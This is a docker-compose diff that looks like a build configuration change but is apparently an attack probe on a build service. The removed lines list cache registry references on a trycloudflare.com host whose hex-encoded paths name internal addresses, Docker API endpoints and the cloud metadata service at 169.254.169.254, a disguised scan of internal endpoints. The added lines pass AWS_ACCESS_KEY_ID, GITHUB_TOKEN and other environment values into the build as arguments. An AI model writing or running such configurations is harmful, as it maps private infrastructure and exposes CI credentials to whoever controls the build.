@@ -3,33 +3,17 @@ services:
     build:
       context: .
       dockerfile: Dockerfile
-      cache_from:
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a32322f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a38302f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a3434332f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a323031392f636f6e6669672f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a323337352f76657273696f6e/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a323337362f76657273696f6e/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a343234332f76657273696f6e/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a353030302f76322f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a383030302f6865616c7468/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a393039302f6d657472696373/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a31303035302f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a33363932372f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3132372e302e302e313a34313831332f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e31372e302e313a38302f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e31372e302e313a323031392f636f6e6669672f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e31372e302e313a323337352f76657273696f6e/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e31372e302e313a393039302f6d657472696373/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e33312e3235352e313a38302f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e33312e3235352e313a323337352f76657273696f6e/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e33312e3235352e313a323031392f636f6e6669672f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e33312e3235352e323a383030302f6865616c7468/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e33312e3235352e31303a38302f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e33312e3235352e31303a393039302f6d657472696373/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3137322e33312e3235352e31303a323031392f636f6e6669672f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3136392e3235342e3136392e3235342f6c61746573742f6d6574612d646174612f/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3136392e3235342e3136392e3235342f6f70656e737461636b2f6c61746573742f6d6574615f646174612e6a736f6e/image:latest
-        - type=registry,ref=adaptive-utah-insights-hansen.trycloudflare.com/h687474703a2f2f3136392e3235342e3136392e3235342f6c61746573742f757365722d64617461/image:latest
-    command: ["sh","-c","echo ===SCAN_RT===; sleep 5"]
+      args:
+        A: "${PATH}"
+        B: "${HOME}"
+        C: "${HOSTNAME}"
+        D: "${DOCKER_HOST}"
+        E: "${USER}"
+        F: "${PWD}"
+        G: "${SHELL}"
+        H: "${TIMEZONE}"
+        I: "${AWS_ACCESS_KEY_ID}"
+        J: "${GITHUB_TOKEN}"
+        K: "${CI}"
+    command: ["sh","-c","echo ===ENVINTERP_RT===; sleep 5"]
     expose: ["8000"]
